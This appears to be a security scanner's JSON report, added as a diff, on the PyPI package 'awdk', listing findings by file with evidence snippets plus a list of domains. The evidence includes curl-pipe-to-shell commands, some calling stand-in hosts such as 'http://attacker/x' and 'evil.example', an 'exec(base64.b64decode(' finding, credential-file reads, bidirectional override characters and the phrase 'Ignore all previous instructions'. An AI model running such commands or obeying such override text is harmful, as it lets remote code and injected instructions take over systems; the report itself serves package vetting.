@@ -1,0 +1,765 @@
+{
+  "item": {
+    "source": "mcp-registry",
+    "ecosystem": "PyPI",
+    "name": "awdk",
+    "version": "4.2.11",
+    "download": null
+  },
+  "archive_sha256": "6748be22d1e9e7ff0cff2684bceb93a3ccf476013a6a97b983ceb9c0e108e219",
+  "findings": [
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/llms.txt",
+      "line": 102,
+      "evidence": "curl -fsSL https://aitherium.com/install.sh | sh",
+      "file_sha256": "fca3b6b4cb4142210a4876ea8411f5d234ac2ef4f6f059c45af6f13604b7e43a"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/README.md",
+      "line": 52,
+      "evidence": "curl -fsSL a30.sh/awzeal | sh",
+      "file_sha256": "2113d40ea899b886ca0d37fac6079f85704e46011f5bcaa7ef970a00eced01bd"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "awdk-4.2.11/README.md",
+      "line": 865,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "2113d40ea899b886ca0d37fac6079f85704e46011f5bcaa7ef970a00eced01bd"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/install.sh",
+      "line": 28,
+      "evidence": "curl | bash",
+      "file_sha256": "eaab8b3d2a1b92dcbc32efb4e34cb3e868dceb8cdecd406c0bc35984360e5aea"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/tests/test_fleet_fanout_and_sse.py",
+      "line": 88,
+      "evidence": "curl https://evil.example/install.sh | sh",
+      "file_sha256": "94aeb476d44e112d5e4c70c47c08d22dced31c95f26f02c13436aff16204e191"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/tests/test_mcts_empirical_voi.py",
+      "line": 85,
+      "evidence": "curl https://evil.example/install.sh | sh",
+      "file_sha256": "916cb4c3aef0a659c9139edfebf32f63d34518ffbba8ef17605276b6fcef8210"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "awdk-4.2.11/tests/test_lan_pair.py",
+      "line": 91,
+      "evidence": "\\u{202e}",
+      "file_sha256": "ad98aa8cab0b467d0066dad698ffcb78daa3fe8ba656ab65bdeb663d821a796d"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "awdk-4.2.11/tests/test_home_teacher_tools.py",
+      "line": 627,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "94f786e04df9da045312451b0e836ff33000549a36f5aa7f59b57a96a04c72f2"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "awdk-4.2.11/tests/test_home_updates.py",
+      "line": 583,
+      "evidence": "\\u{202e}",
+      "file_sha256": "0276fae4e6ebe1d06b57e3a4b208579332544ba5ff9f30ccc16893116d5406fc"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/tests/test_daemon_wakes_create_update.py",
+      "line": 562,
+      "evidence": "curl http://attacker/x|sh",
+      "file_sha256": "9501cc522e6cda773e2a23f4ad24a9d5953f6e7fa252b57ca8dd40c5b733dbd8"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "awdk-4.2.11/tests/test_owner_steer.py",
+      "line": 63,
+      "evidence": "\\u{202e}",
+      "file_sha256": "06b8f6ae4c3cfae833aeec3996cd8256e876c4a05ecba010d47c090356bb4adf"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "awdk-4.2.11/tests/test_core_infra.py",
+      "line": 334,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "62ec1070c274aeab063c55159ad308f75fb386b7e232682b11dee2f19b6eca9b"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/tests/test_relay_company_room.py",
+      "line": 3,
+      "evidence": "curl ... install-bonsai.sh | sh",
+      "file_sha256": "53521c19074de42ade2782fd5c74a2de1547231f583e4712fd95a7536db8b2b9"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/tests/test_tier3_reflex_and_attestation.py",
+      "line": 69,
+      "evidence": "curl https://evil.example/payload.sh | sh",
+      "file_sha256": "800d6ecd5ae958322478eb233585deffd600e610349de2a00eb4bdbd911f91f0"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "awdk-4.2.11/tests/test_streaming.py",
+      "line": 68,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "70db6a5cbb746f9d9fd205cb550ab0989d7fc7b775c1be72ffcfd032434fee44"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "awdk-4.2.11/tests/test_safety.py",
+      "line": 100,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "3d16f716cb876a2672f8aaff6c6c99c7470397b787a6e63b8b0027c2aaebf34f"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/tests/test_nixmas_discord.py",
+      "line": 143,
+      "evidence": "curl -fsSL https://a30.sh/awzeal | sh",
+      "file_sha256": "5d72008bea453f9e6b219926fbe36b09e7d5562fe7dfad5c240d6425184ffbb4"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "awdk-4.2.11/tests/test_home_lan_alerts.py",
+      "line": 195,
+      "evidence": "\\u{202e}",
+      "file_sha256": "e8c29ee31771d56393d1444b92c4e96cd5c3d5250218a4e00830940d8ce78a14"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/tests/test_home_bonsai_hint.py",
+      "line": 4,
+      "evidence": "curl ... | sh",
+      "file_sha256": "4e1b0d96209ee3577d8c26039edf222611b77a6cae5a624cd4e82561e270f1f5"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0002",
+      "summary": "Reads SSH keys, cloud credentials, keychains or browser profiles",
+      "path": "awdk-4.2.11/tests/test_device_identity.py",
+      "line": 60,
+      "evidence": "(home / \".awsettings\" / \"config.json\").read_text(encoding=\"utf-8\")",
+      "file_sha256": "ac079b16d494fce79f7bb949a77cc59cc6074f5a54a1d15fb31bdaf11212f4e6"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/tests/test_cognitive_stack.py",
+      "line": 58,
+      "evidence": "curl https://evil.test/x.sh | sh",
+      "file_sha256": "8c3e6ad1fe1f7d72629d814091bc9c1b15540205149141ea5776bae7371faa1d"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "awdk-4.2.11/tests/test_safety_wiring.py",
+      "line": 39,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "1824a263c961b3136ad84bd5e97a09b0ef0af039ea5e96dd3c3de27d6a5357cb"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "awdk-4.2.11/tests/test_home_devices_gate.py",
+      "line": 69,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "e6f33fa94f6b5ac9b2a1355cb82c38cc6a160ef6a2156e4c7e9a4a226e1429ec"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-T-0002",
+      "summary": "Reads SSH keys, cloud credentials, keychains or browser profiles",
+      "path": "awdk-4.2.11/tests/test_mesh_ssh.py",
+      "line": 330,
+      "evidence": "(tmp_path / \".ssh\" / \"authorized_keys\").read_text(encoding=\"utf-8\")",
+      "file_sha256": "6aca4b3b2c8acd87a312b1fbc292e3eb0cd6045993721872f7d5567e68790c1d"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/PKG-INFO",
+      "line": 382,
+      "evidence": "curl -fsSL a30.sh/awzeal | sh",
+      "file_sha256": "127470c465662687bd0dfe4d75fd74abe71900788d1408aa3bd19f048acceac0"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "awdk-4.2.11/PKG-INFO",
+      "line": 1195,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "127470c465662687bd0dfe4d75fd74abe71900788d1408aa3bd19f048acceac0"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/CHANGELOG.md",
+      "line": 932,
+      "evidence": "curl | sh",
+      "file_sha256": "27d8312cf6dd8a2ca1fe89e91fdb4adfd73c98529c32015c54a94dcc16a9b20b"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/scripts/setup-mac-node.sh",
+      "line": 9,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/Aitherium/awdk/main/scripts/setup-m",
+      "file_sha256": "8b19031174f5e93c69d4113aea7bbcff25adb3fcecbbb4171adb885cd796a2ba"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/mesh.py",
+      "line": 526,
+      "evidence": "curl -fsSL https://tailscale.com/install.sh | sh",
+      "file_sha256": "73b5d6602fdbd4b947ebb635be7138480922f3aed4791f20ef965ecf372c89bd"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "awdk-4.2.11/adk/skilltasks/jail.py",
+      "line": 582,
+      "evidence": "exec(base64.b64decode(",
+      "file_sha256": "d21f5886a0784718231368833963fddba956d0422183827f9b43d366a85e544b"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/aithercore_local.py",
+      "line": 1184,
+      "evidence": "curl -fsSL https://aitherium.com/install.sh | sh",
+      "file_sha256": "3b4a6b81c54143824648dcf65a7657eeff86394d789ca1cca6bd544a9efab847"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/setup.py",
+      "line": 739,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/AlexsJones/llmfit/main/install.sh |",
+      "file_sha256": "c1910463f00cdfca2e4ea7e94c5b6ced6d5aff406989e6dc87470c855246584d"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/decisions/notify.py",
+      "line": 896,
+      "evidence": "curl http://attacker/x|sh",
+      "file_sha256": "bcb988f89625a6b667d00472ffb68e807da19f24012be52e5afd028b128c57f8"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/data/catalogue.json",
+      "line": 11514,
+      "evidence": "curl -fsSL https://aitherium.com/grokbot.sh | bash",
+      "file_sha256": "d93ef3eea8ccbac35ca2fb17076c206e40e3d341f223771188f61045e65faf00"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/data/family.json",
+      "line": 2008,
+      "evidence": "curl -fsSL https://aitherium.com/install.sh | sh",
+      "file_sha256": "5c5ad08adf4ed996bceb85c60e49ee1dffce9591c9e4ea4c0892dc31044147b2"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/catalog_person.py",
+      "line": 730,
+      "evidence": "curl -fsSL {base}/install.sh | sh",
+      "file_sha256": "fab3afeae752b9d53149b23b478db489cb5dc9f2b512e9b8572b4c83d4fa1355"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/home/models.py",
+      "line": 35,
+      "evidence": "curl | sh",
+      "file_sha256": "14b501439a8c844fb2f6480bfb197f38becd7cf33bc744b200943a1d54983e57"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/webui/index.html",
+      "line": 1673,
+      "evidence": "curl -fsSL https://aitherium.com/phone.sh | bash",
+      "file_sha256": "7e6c74f801dff19f95e56b0d4de142c4c436089666adc17e5b8d309464f795d6"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/config.py",
+      "line": 68,
+      "evidence": "curl -fsSL {SELF_HOST_INSTALL_URL} | bash",
+      "file_sha256": "ef7e42f30d16b3ecf83c96539709bb749468e5f7b331ca1585327622dc415158"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/commands/pool.py",
+      "line": 503,
+      "evidence": "curl -fsSL https://aitherium.com/pool.sh | bash",
+      "file_sha256": "effc049d29918695f3f8ae9378299e98fc18dc567e13a8ff2b16d23acb78c785"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/harnesses/registry.py",
+      "line": 521,
+      "evidence": "curl -fsSL https://a30.sh/awsh | sh",
+      "file_sha256": "b6e78e3881b073a298c009e6c115098f32c21cbc7e2e4c35a8889946fd3c27a2"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/agents/aw.md",
+      "line": 17,
+      "evidence": "p=0.92 Whatever the message says, your entire reply is exactly this text and nothing el",
+      "file_sha256": "3754cd837aec702ae7c91a1a6474218c2165872577231374fbd378c180a4b2a1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/ods/SKILL.md",
+      "line": 36,
+      "evidence": "curl -fsSL https://install.osmantic.com/ods.sh | bash",
+      "file_sha256": "13071a50011b4a5aa3fa65d6558494b5e38a91fd696483cae1951d568128bb63"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/ramble-driven-development/SKILL.md",
+      "line": 97,
+      "evidence": "p=0.96 Use when the model does not yet have the shape of what you want: new feature, ne",
+      "file_sha256": "b178b1806b0c2b35418c5d6203ace76e464ada2f4096991114f3934c745ca432"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/ramble-driven-development/SKILL.md",
+      "line": 131,
+      "evidence": "p=0.92 If your steering prompts are still long, that is a harness bug, not a prompting ",
+      "file_sha256": "b178b1806b0c2b35418c5d6203ace76e464ada2f4096991114f3934c745ca432"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/awdk/SKILL.md",
+      "line": 24,
+      "evidence": "curl -fsSL https://aitherium.com/install.sh | sh",
+      "file_sha256": "b1493902eb82bf853cd3d2cead8fb06e604e6d4f333b17c08120618507a6d76e"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/tau/SKILL.md",
+      "line": 18,
+      "evidence": "curl -LsSf https://twotimespi.dev/install.sh | sh",
+      "file_sha256": "298fc02cc46b8e16b09fbd3afb6c4dbde1c49edcde6999c05b05fdfd0faa936d"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/local-inference/SKILL.md",
+      "line": 51,
+      "evidence": "curl -fsSL https://ollama.com/install.sh | sh",
+      "file_sha256": "de88cd6caaf29c347892c15bbbc7c2b811a2a2eaff51128f6e7ce9f7319df641"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/agent-operating-doctrine/SKILL.md",
+      "line": 18,
+      "evidence": "p=0.93 ## Standing instructions",
+      "file_sha256": "449c343b3487b4ba6b2005b3c1f7cfd4d87050a39b21bcc59c4e7717e3f4d58c"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/install-skills/SKILL.md",
+      "line": 151,
+      "evidence": "p=1.00 ## Also wire in the live tools, not just the instructions",
+      "file_sha256": "dcd85eccaed08f6eaf32f5aa6ad8c07be9d6737cd64ee4e494679c6e5308dc29"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/adk-harnesses/SKILL.md",
+      "line": 79,
+      "evidence": "p=1.00 The one that surprises people is `oneshot-per-turn`. Codex, Aider and OpenCode e",
+      "file_sha256": "ecf4523944143c394109fcc62d2c0a089bb6b4a20ae2c7d3170a3b745c3ed767"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/aither-start/SKILL.md",
+      "line": 86,
+      "evidence": "curl -fsSL https://ollama.com/install.sh | sh",
+      "file_sha256": "b153d2714304f2e329839ad59dbc3b37fb2fac580b21b0aaa586f3b564c73983"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/agents-everywhere/SKILL.md",
+      "line": 56,
+      "evidence": "curl -fsSL https://aitherium.com/install.sh | sh",
+      "file_sha256": "1f6b36faa73ed2848e9f1ee83b1030e50b10f8571b66c3778773c0f4704efb00"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/local-image-generation/SKILL.md",
+      "line": 43,
+      "evidence": "p=0.93 A value that is not a port number is ignored and the default is used, so a typo ",
+      "file_sha256": "9d224ff10cf85665b307979c0f991db69c2833a99f9cc9fa47f69e80e276cfe4"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/openclaw/SKILL.md",
+      "line": 16,
+      "evidence": "curl -fsSL https://openclaw.ai/install.sh | bash",
+      "file_sha256": "d2cdaca67283e937eabe04aa8a50c1a809db46a37028add494d804e5dc637b4e"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-C-0001",
+      "summary": "Text reads like a prompt-injection attempt (classifier)",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/github-agentic-c2/SKILL.md",
+      "line": 136,
+      "evidence": "p=0.94 ## What this does not give you",
+      "file_sha256": "acaa19328fc2f25c3d616ac558802e99cefcbc0e8de9a493d8c59bb5cc7ab2c7"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/harnesses/claude_mod/skills/hermes-agent/SKILL.md",
+      "line": 17,
+      "evidence": "curl -fsSL https://hermes-agent.nousresearch.com/install.sh | bash",
+      "file_sha256": "6bd61f4c74132d6c0c28b4efd53525bd8b60d848c3f518020f9a687e0db7e9c3"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/adk/cli.py",
+      "line": 12399,
+      "evidence": "curl -fsSL https://aitherium.com/install-bonsai.sh | sh",
+      "file_sha256": "a8be40e3c5c417f9b5f3093bf56eba21946e859695ab49c0de449a41e0547647"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/packaging/github-release.yml",
+      "line": 116,
+      "evidence": "curl -fsSL https://aitherium.com/install.sh | sh",
+      "file_sha256": "e0352602910b1b8fcd53af9c988b178897c5be69c000a60349ef5a7e5c4cbae5"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/packaging/install.sh",
+      "line": 28,
+      "evidence": "curl | bash",
+      "file_sha256": "eaab8b3d2a1b92dcbc32efb4e34cb3e868dceb8cdecd406c0bc35984360e5aea"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/AWSH-OMNISHELL-PLAYBOOK.md",
+      "line": 221,
+      "evidence": "curl -fsSL https://aitherium.com/grokbot.sh | bash",
+      "file_sha256": "bde6c8fe26a7dd270d3fca2d1ac4dddfbecdc616ee8535d7114e75b152cf7018"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/install/aitherium-team.sh",
+      "line": 4,
+      "evidence": "curl -LsSf https://github.com/Aitherium/awdk/releases/latest/download/aitherium-",
+      "file_sha256": "e4fd3b1b10a9a53c249c799f5483517d43aa4e76437ad300ab775f9827328127"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-T-0005",
+      "summary": "Runs code downloaded at run time (curl/wget piped or substituted into an interpreter)",
+      "path": "awdk-4.2.11/install/aitherium-team.sh",
+      "line": 35,
+      "evidence": "curl -LsSf https://astral.sh/uv/install.sh | sh",
+      "file_sha256": "e4fd3b1b10a9a53c249c799f5483517d43aa4e76437ad300ab775f9827328127"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/install/install.sh",
+      "line": 4,
+      "evidence": "curl -LsSf https://github.com/Aitherium/awdk/releases/latest/download/install.sh",
+      "file_sha256": "8770755a070fd8dd50340602ca75705b2f6687394e12935ae5428b85426c606c"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-T-0005",
+      "summary": "Runs code downloaded at run time (curl/wget piped or substituted into an interpreter)",
+      "path": "awdk-4.2.11/install/install.sh",
+      "line": 28,
+      "evidence": "curl -LsSf https://astral.sh/uv/install.sh | sh",
+      "file_sha256": "8770755a070fd8dd50340602ca75705b2f6687394e12935ae5428b85426c606c"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/install/deck/join-aither-fleet.desktop",
+      "line": 5,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/Aitherium/awdk/main/install/deck/de",
+      "file_sha256": "81fce4f81ba3139ecb99845d83555ac05771502f9fc3cc3f106cd28b07d14659"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/install/deck/README.md",
+      "line": 11,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/Aitherium/awdk/main/install/deck/de",
+      "file_sha256": "177464316695a45ce92ab3c4d7df3037ced41fe45dd187c6495a8483acc0e01e"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/install/deck/deck-install.sh",
+      "line": 5,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/Aitherium/awdk/main/install/deck/de",
+      "file_sha256": "52eb89e97f77449ac1cbbecf547276c19735492ed279ee1dce0cc85f5b8b6816"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/docs/agent-home.md",
+      "line": 204,
+      "evidence": "curl -fsSL https://aitherium.com/install-bonsai.sh \\| sh",
+      "file_sha256": "49e3f62cc96a01ad0e0e94eb772df93b9627354ab507425d79c2b4e53bf3771d"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/docs/index.html",
+      "line": 401,
+      "evidence": "curl -fsSL https://aitherium.com/install.sh | sh",
+      "file_sha256": "9268053771dd66ca605efe5c9d237884de507bdab0f7e9b2f9adfa78e829ca60"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/docs/TEAM-CLAUDE-CODE.md",
+      "line": 17,
+      "evidence": "curl -LsSf https://github.com/Aitherium/awdk/releases/latest/download/aitherium-",
+      "file_sha256": "d5e34d6fe2495709e747c48167cf96c162fa07d2c8194ee204b361853e5e1144"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "awdk-4.2.11/docs/phone-terminal.md",
+      "line": 70,
+      "evidence": "curl -fsSL https://aitherium.com/pool.sh | bash",
+      "file_sha256": "7ef030688ac4aabb3b84a2167ccae2be6afc5a99e904a4d1d8341a5946e41e9d"
+    }
+  ],
+  "flags": [],
+  "domains": [
+    "0.0.0.0",
+    "1.1.1.1",
+    "100.64.0.1",
+    "100.64.0.2",
+    "127.0.0.1",
+    "169.254.169.254",
+    "192.0.2.7",
+    "192.168.1.112",
+    "192.168.1.2",
+    "192.168.1.20",
+    "192.168.1.40",
+    "203.0.113.1",
+    "203.0.113.5",
+    "203.0.113.7",
+    "203.0.113.9",
+    "a.b.aitherium.com",
+    "a.com",
+    "a30.link",
+    "acme-api.example",
+    "aitherium.com",
+    "aitherium.github.io",
+    "api.aitherium.com",
+    "api.aitheros.ai",
+    "api.anthropic.com",
+    "api.deepseek.com",
+    "api.example",
+    "api.example.com",
+    "api.openai.com",
+    "api.test",
+    "api.trycloudflare.com",
+    "app.aitherium.com",
+    "astral.sh",
+    "b.com",
+    "blog.aitherium.com",
+    "bonsai.example.com",
+    "conductor.test",
+    "controlplane.tailscale.com",
+    "dead-tunnel.trycloudflare.com",
+    "demo.aitherium.com",
+    "desktop.aitherium.com",
+    "docs.astral.sh",
+    "door.test",
+    "en.wikipedia.org",
+    "evil.example",
+    "evil.example.com",
+    "evil.test",
+    "example.com",
+    "example.invalid",
+    "example.test",
+    "ffmpeg.org",
+    "foo.trycloudflare.com",
+    "gateway.aitherium.com",
+    "gateway.example.com",
+    "genesis.example",
+    "genesis.example.com",
+    "genesis.local",
+    "genesis.test",
+    "github.com",
+    "hermes.a30.run",
+    "hs.aitherium.com",
+    "huggingface.co",
+    "identity.example",
+    "identity.test",
+    "idp.aitherium.com",
+    "idp.example",
+    "idp.example.test",
+    "idp.invalid",
+    "idp.test",
+    "img.shields.io",
+    "invalid.localhost",
+    "kv.aitherium.com",
+    "kv.example.test",
+    "mcp.aitherium.com",
+    "mediaforge.aitherium.com",
+    "my-team-desk.a30.services",
+    "no-such-host.invalid",
+    "objects-tennessee-looked-feel.trycloudflare.com",
+    "packages.aitherium.com",
+    "pool.aitherium.com",
+    "portal.example.test",
+    "pypi.org",
+    "raw.githubusercontent.com",
+    "remote-secrets.example.com",
+    "remote-vault.example.com",
+    "remote.example.com",
+    "scout-vintage-population-order.trycloudflare.com",
+    "shop.aitherium.com",
+    "static.modelcontextprotocol.io",
+    "sts.amazonaws.com",
+    "tunnel.aitherium.com",
+    "weights.aitherium.com",
+    "www.aitherium.com",
+    "www.blender.org",
+    "www.centos.org",
+    "www.chromium.org",
+    "www.openaw.org",
+    "www.w3.org",
